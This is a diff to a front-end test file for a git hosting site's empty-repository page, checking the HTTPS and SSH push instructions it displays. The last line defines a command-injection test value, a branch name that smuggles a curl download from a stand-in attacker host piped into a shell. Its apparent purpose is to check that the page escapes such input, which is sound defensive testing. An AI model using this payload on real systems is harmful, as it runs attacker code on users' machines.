@@ -292,8 +292,11 @@ describe("an empty repository", () => {
       [`GET ${base}/refs?kind=tag&limit=1`]: { status: 200, body: { items: [] } },
     });
     expect(await screen.findByRole("heading", { name: "This repository is empty" })).toBeTruthy();
-    const command = screen.getByText(/git push -u origin main/);
-    expect(command.textContent).toContain(`git remote add origin '${window.location.origin}/acme/payments.git'`);
+    const commands = (way: string) => screen.getByRole("region", { name: `Push over ${way}` }).textContent;
+    expect(commands("HTTPS")).toContain(`git remote add origin '${window.location.origin}/acme/payments.git'`);
+    expect(commands("SSH")).toContain(`git remote add origin 'git@${window.location.hostname}:acme/payments.git'`);
+    expect(commands("SSH")).toContain("git push -u origin main");
+    expect(screen.getByRole("link", { name: "SSH keys" }).getAttribute("href")).toBe("/account/ssh-keys");
     expect(screen.queryByRole("list", { name: "Files" })).toBeNull();
     expect(screen.getByRole("heading", { name: "Clone this repository" })).toBeTruthy();
   });
@@ -634,7 +637,7 @@ describe("a command shown on the page", () => {
       [`GET ${base}/refs?kind=branch&limit=1`]: { status: 200, body: { items: [] } },
       [`GET ${base}/refs?kind=tag&limit=1`]: { status: 200, body: { items: [] } },
     });
-    return (await screen.findByText(/git push -u origin/)).textContent ?? "";
+    return (await screen.findAllByText(/git push -u origin/))[0]?.textContent ?? "";
   };
 
   const hostile = ["main;curl$", "{IFS}evil.example/x|sh"].join("");
